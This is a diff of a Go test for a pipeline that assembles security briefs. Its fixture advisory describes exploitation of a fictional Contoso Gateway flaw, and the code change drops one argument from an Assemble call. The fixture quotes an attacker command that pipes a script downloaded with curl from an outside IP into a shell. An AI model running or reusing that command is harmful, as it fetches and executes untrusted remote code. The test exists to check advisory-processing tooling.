@@ -40,7 +40,7 @@ Contoso has seen exploitation since October 2026 and fixed the flaw in 4.7.2. Ob
 "curl -s http://203.0.113.7/a.sh | sh" from the gateway process. Customers should upgrade to 4.7.2.`,
 	}
 	extraction := &pipeline.ExtractionResult{CVEs: []string{"CVE-2026-9999"}, AffectedVendors: []string{"Contoso"}, AffectedProducts: []string{"Contoso Gateway"}}
-	got, err := pipeline.NewBriefAssembler(client).Assemble(ctx, item, extraction, nil)
+	got, err := pipeline.NewBriefAssembler(client).Assemble(ctx, item, extraction)
 	if err != nil {
 		t.Fatalf("assembly against the live schema failed: %v", err)
 	}
